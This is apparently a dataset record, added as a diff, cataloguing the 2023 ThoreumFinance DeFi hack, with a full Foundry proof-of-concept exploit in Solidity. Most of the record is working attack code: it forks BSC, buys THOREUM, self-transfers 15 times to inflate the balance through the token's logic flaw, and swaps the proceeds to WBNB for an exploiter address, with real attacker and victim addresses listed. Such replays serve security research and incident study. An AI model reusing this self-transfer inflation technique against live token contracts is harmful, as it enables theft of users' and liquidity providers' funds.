@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230119_thoreumfinance",
+  "slug": "thoreumfinance_businesslogicfl",
+  "vuln_type": "business logic flaw",
+  "protocol_name": "- ThoreumFinance",
+  "attack_date": "2023-01-19",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- ThoreumFinance - business logic flaw - Lost: ~2000 BNB - Lost: ~2000 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~2000 BNB (6 BNB in this tx)\n// Attacker : 0x1ae2dc57399b2f4597366c5bf4fe39859c006f99\n// Attack Contract : 0x7d1e1901226e0ba389bfb1281ede859e6e48cc3d\n// Vulnerable Contract : 0xce1b3e5087e8215876af976032382dd338cf8401\n// Attack Tx : https://bscscan.com/tx/0x3fe3a1883f0ae263a260f7d3e9b462468f4f83c2c88bb89d1dee5d7d24262b51\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/token/0xce1b3e5087e8215876af976032382dd338cf8401#code\n\n// @Analysis\n// Ancilia : https://twitter.com/AnciliaInc/status/1615944396134043648\n\nCheatCodes constant cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\nIPancakeRouter constant router = IPancakeRouter(payable(0x3a6d8cA21D1CF76F653A67577FA0D27453350dD8));\n\naddress constant wbnb_addr = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant thoreum_addr = 0xCE1b3e5087e8215876aF976032382dd338cF8401;\naddress constant wbnb_thoreum_lp_addr = 0xd822E1737b1180F72368B2a9EB2de22805B67E34;\naddress constant exploiter = 0x1285FE345523F00AB1A66ACD18d9E23D18D2e35c;\nIWBNB constant wbnb = IWBNB(payable(wbnb_addr));\nTHOREUMInterface constant THOREUM = THOREUMInterface(thoreum_addr);\n\ncontract Attacker is Test {\n    //  forge test --contracts ./src/test/ThoreumFinance_exp.sol -vvv\n    function setUp() public {\n        cheat.label(address(router), \"router\");\n        cheat.label(thoreum_addr, \"thoreum\");\n        cheat.label(exploiter, \"exploiter\");\n        cheat.label(wbnb_addr, \"wbnb\");\n        cheat.label(wbnb_thoreum_lp_addr, \"wbnb_thoreum_lp\");\n        cheat.createSelectFork(\"bsc\", 24_913_171);\n    }\n\n    function testExploit() public {\n        Exploit exploit = new Exploit();\n        emit log_named_decimal_uint(\"[start] Attacker wbnb Balance\", wbnb.balanceOf(exploiter), 18);\n        exploit.harvest();\n        emit log_named_decimal_uint(\"[End] Attacker wbnb Balance\", wbnb.balanceOf(exploiter), 18);\n    }\n}\n\ncontract Exploit is Test {\n    function harvest() public {\n        //  step1: get some  thoreum token\n        vm.deal(address(this), 0.003 ether);\n        wbnb.deposit{value: 0.003 ether}();\n        wbnb.approve(address(router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(wbnb);\n        path[1] = address(THOREUM);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            0.003 ether, 0, path, address(this), block.timestamp\n        );\n        emit log_named_decimal_uint(\"[INFO] address(this) thoreum  balance : \", THOREUM.balanceOf(address(this)), 18);\n\n        //  step2: loop transfer function 15 times\n        for (uint256 i = 0; i < 15; i++) {\n            THOREUM.transfer(address(this), THOREUM.balanceOf(address(this)));\n            emit log_named_decimal_uint(\n                \"[INFO] address(this) thoreum  balance : \", THOREUM.balanceOf(address(this)), 18\n            );\n        }\n\n        //step3: swap thoreum to wbnb\n        THOREUM.approve(address(router), type(uint256).max);\n        wbnb.approve(wbnb_thoreum_lp_addr, type(uint256).max);\n        address[] memory path2 = new address[](2);\n        path2[0] = address(THOREUM);\n        path2[1] = address(wbnb);\n        emit log_named_decimal_uint(\"[INFO] address(this) thoreum  balance : \", THOREUM.balanceOf(address(this)), 18);\n        while (THOREUM.balanceOf(address(this)) > 40_000 ether) {\n            emit log_named_decimal_uint(\"[INFO] address(exploiter) wbnb  balance : \", wbnb.balanceOf(exploiter), 18);\n            router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                40_000 ether, 0, path2, exploiter, block.timestamp\n            );\n        }\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            THOREUM.balanceOf(address(this)), 0, path2, exploiter, block.timestamp\n        );\n    }\n\n    receive() external payable {}\n}\n\ninterface THOREUMInterface is IERC20 {\n    function deposit() external payable;\n    function withdraw(\n        uint256 wad\n    ) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-01/ThoreumFinance_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~2000 BNB"
+  }
+}
